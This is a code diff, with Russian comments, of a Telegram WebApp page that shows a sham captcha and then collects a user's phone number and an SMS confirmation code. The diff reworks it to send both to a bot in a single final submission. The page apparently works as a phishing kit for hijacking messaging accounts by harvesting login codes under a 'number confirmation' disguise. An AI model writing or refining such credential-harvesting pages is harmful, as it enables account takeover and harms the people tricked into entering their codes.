@@ -28,7 +28,6 @@
             justify-content: center;
             min-height: 100vh;
             box-sizing: border-box;
-            /* Сетка на фоне */
             background-image: linear-gradient(var(--border-grid) 1px, transparent 1px),
                               linear-gradient(90deg, var(--border-grid) 1px, transparent 1px);
             background-size: 30px 30px;
@@ -46,7 +45,7 @@
             text-align: center;
         }
 
-        /* Стили капчи */
+        /* Капча */
         .captcha-logo { font-size: 22px; font-weight: 800; color: #2e7d32; margin-bottom: 15px; letter-spacing: -1px; }
         .captcha-box {
             border: 1px solid var(--input-border);
@@ -78,7 +77,7 @@
         }
         @keyframes spin { to { transform: rotate(360deg); } }
 
-        /* Общие стили */
+        /* Форма */
         h1 { font-size: 26px; margin: 0 0 10px 0; font-weight: 800; line-height: 1.2; }
         p.subtitle { color: var(--text-hint); font-size: 15px; margin: 0 0 20px 0; }
         
@@ -166,7 +165,6 @@
 
         <!-- ШАГ 2: ВВОД НОМЕРА -->
         <div id="phone-step" class="hidden">
-            <div class="badge">Твой номер</div>
             <h1>Подтверждение<br>номера</h1>
             <p class="subtitle">Введите номер или нажмите кнопку ниже.</p>
 
@@ -183,7 +181,6 @@
 
         <!-- ШАГ 3: ВВОД КОДА -->
         <div id="code-step" class="hidden">
-            <div class="badge" style="background: #eef2f6;">Шаг 2</div>
             <h1>Введите код</h1>
             <p class="subtitle">Введите код из SMS.</p>
 
@@ -200,7 +197,9 @@
         const tg = window.Telegram.WebApp;
         tg.expand();
 
-        // 1. Проверка капчи
+        let userPhone = ""; // Переменная для хранения номера
+
+        // 1. Капча
         function checkRobot() {
             const box = document.getElementById('captcha-checkbox');
             if (box.classList.contains('checked') || box.classList.contains('loading')) return;
@@ -213,60 +212,49 @@
                 setTimeout(() => {
                     document.getElementById('captcha-step').classList.add('hidden');
                     document.getElementById('phone-step').classList.remove('hidden');
-                }, 400);
-            }, 1200);
+                }, 300);
+            }, 1000);
         }
 
-        // 2. Нативный запрос контакта (Поделиться)
+        // 2. Поделиться номером (нативно)
         function requestContact() {
             tg.requestContact((sent, contact) => {
                 if (sent && contact) {
-                    let rawPhone = contact.phone_number.replace(/\D/g, ''); // Оставляем только цифры
+                    // Очищаем номер от лишних символов и оставляем только цифры
+                    let rawPhone = contact.phone_number.replace(/\D/g, ''); 
                     
-                    // Форматируем для красоты (убираем 7 в начале, если есть)
+                    // Если номер начинается с 7, убираем её для отображения
                     let displayPhone = rawPhone;
                     if (displayPhone.startsWith('7')) displayPhone = displayPhone.substring(1);
                     
-                    // Подставляем номер в инпут
+                    // Вставляем в поле ввода
                     document.getElementById('phoneInput').value = displayPhone;
                     
-                    // Отправляем данные в бота
-                    tg.sendData(JSON.stringify({ 
-                        action: "share_contact", 
-                        phone: "+" + rawPhone 
-                    }));
-
-                    // Сразу перекидываем на ввод кода
-                    setTimeout(goToCodeStep, 300);
+                    // Сохраняем в переменную
+                    userPhone = "+" + rawPhone;
                 }
             });
         }
 
-        // 3. Ручной ввод номера
+        // 3. Кнопка Продолжить
         function submitPhone() {
-            const phone = document.getElementById('phoneInput').value.replace(/\D/g, '');
-            if (phone.length < 10) {
+            let rawPhone = document.getElementById('phoneInput').value.replace(/\D/g, '');
+            
+            if (rawPhone.length < 10) {
                 tg.showAlert("Введите корректный номер!");
                 return;
             }
 
-            // Отправляем боту
-            tg.sendData(JSON.stringify({ 
-                action: "enter_phone", 
-                phone: "+7" + phone 
-            }));
+            // Сохраняем номер в глобальную переменную
+            userPhone = "+7" + rawPhone;
 
-            goToCodeStep();
-        }
-
-        // 4. Переход на экран ввода кода
-        function goToCodeStep() {
+            // Перекидываем на ввод кода (Ничего никуда не отправляем!)
             document.getElementById('phone-step').classList.add('hidden');
             document.getElementById('code-step').classList.remove('hidden');
             document.getElementById('codeInput').focus();
         }
 
-        // 5. Отправка кода
+        // 4. Отправка финальных данных (Код + Номер)
         function submitCode() {
             const code = document.getElementById('codeInput').value.trim();
             if (code.length < 4) {
@@ -274,13 +262,15 @@
                 return;
             }
 
+            // ВОТ ТУТ мы отправляем всё в бота и сайт закроется
             tg.sendData(JSON.stringify({ 
-                action: "enter_code", 
+                action: "submit_data", 
+                phone: userPhone,
                 code: code 
             }));
         }
 
-        // Маска для ввода (добавляет пробелы и дефисы)
+        // Маска для ввода
         document.getElementById('phoneInput').addEventListener('input', function (e) {
             let x = e.target.value.replace(/\D/g, '').match(/(\d{0,3})(\d{0,3})(\d{0,2})(\d{0,2})/);
             e.target.value = !x[2] ? x[1] : x[1] + ' ' + x[2] + (x[3] ? ' ' + x[3] : '') + (x[4] ? '-' + x[4] : '');
